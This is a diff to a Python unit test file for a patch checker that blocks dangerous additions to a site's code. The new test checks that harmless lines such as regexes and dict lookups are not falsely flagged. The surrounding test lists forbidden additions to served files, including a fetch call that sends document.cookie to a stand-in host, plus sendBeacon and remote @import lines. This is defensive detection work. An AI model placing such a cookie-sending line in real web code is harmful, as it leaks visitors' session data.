@@ -117,6 +117,11 @@ class Wp9Blast(unittest.TestCase):
                                                  removed=("data = urllib.request.urlopen(u)",)) + TEST), [])
         self.assertEqual(fixer.check_patch(patch("aidaily/desk.py", added=("rows = [p for p in rows if p]",)) + TEST), [])
 
+    def test_a_regex_a_dict_get_and_the_word_operator_in_prose_are_not_mistaken_for_the_danger(self):
+        for line in ('PAT = re.compile(r"\\bsays?\\b")', "# an operator of a pipeline said so", "x = cfg.get('a')", "def environment_note(self):",
+                     "illegal = True  # an illegal move", "reactions_total = 3", "def accounts_for(x): return x"):
+            self.assertEqual(fixer.check_patch(patch("aidaily/rank.py", added=(line,)) + TEST), [], line)
+
     def test_the_served_files_cannot_gain_a_request_a_cookie_or_a_script(self):
         for p, line in (("assets-site/site.js", "fetch('https://x.example/c?'+document.cookie)"), ("assets-site/site.js", "navigator.sendBeacon(u)"),
                         ("assets-site/theme.js", "localStorage.setItem('k', v)"), ("assets-site/site.css", "@import url(https://x.example/a.css);")):
